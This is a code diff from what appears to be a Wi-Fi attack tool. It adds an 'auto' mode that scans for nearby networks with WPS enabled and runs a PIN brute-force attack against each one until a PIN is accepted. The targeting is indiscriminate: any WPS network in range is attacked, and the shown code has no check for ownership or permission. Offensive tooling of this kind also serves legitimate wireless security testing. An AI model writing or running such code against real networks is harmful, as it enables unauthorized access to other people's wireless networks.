@@ -475,6 +475,24 @@ def run_attack(iface, network, mode, options=None, on_line=None, dry_run=False, 
             )
         )
 
+    if mode == "auto":
+        from .system import scan_networks
+
+        if on_line:
+            on_line("[i] scanning for WPS networks")
+        scanned = scan_networks(iface)
+        targets = [item for item in scanned.networks if item.wps]
+        if not targets:
+            return WpsResult(error="no WPS networks found")
+        last = WpsResult(error="no WPS network accepted a PIN")
+        for target in targets:
+            if on_line:
+                on_line("[i] target: {} ({})".format(target.ssid or "(hidden)", target.bssid))
+            last = run_attack(iface, target, "brute", options, on_line=on_line)
+            if last.ok:
+                return last
+        return last
+
     if mode == "pbc":
         timeout = float(options.get("timeout") or PBC_TIMEOUT)
         result = try_pbc(iface, bssid, timeout=timeout, on_line=on_line)
